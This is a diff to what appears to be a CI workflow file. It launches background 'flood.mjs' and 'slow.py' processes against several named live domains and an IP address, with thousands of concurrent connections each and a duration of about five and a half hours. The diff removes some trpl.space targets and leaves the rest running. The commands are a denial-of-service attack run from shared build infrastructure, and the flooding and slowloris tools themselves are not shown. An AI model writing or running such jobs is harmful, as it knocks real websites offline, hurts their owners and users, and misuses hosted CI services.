@@ -33,11 +33,8 @@ jobs:
           node flood.mjs https://ascard.hallojanu.me/ -c 1500 -z 19800 --no-keepalive &
           node flood.mjs https://context.hallojanu.me/ -c 1000 -z 19800 --no-keepalive &
           node flood.mjs https://tapakgeo.web.id/ -c 2000 -z 19800 --no-keepalive &
-          node flood.mjs https://trpl.space/ -c 3000 -z 19800 --no-keepalive &
-          node flood.mjs https://trpl.space/api/projects -c 2000 -z 19800 --no-keepalive &
           node flood.mjs http://4.197.153.178/ -c 1500 -z 19800 --no-keepalive &
           python3 slow.py https://hallojanu.me/ -c 6000 &
           python3 slow.py https://sampaimana.hallojanu.me/ -c 4000 &
-          python3 slow.py https://trpl.space/ -c 5000 &
           python3 slow.py https://tapakgeo.web.id/ -c 3000 &
           wait
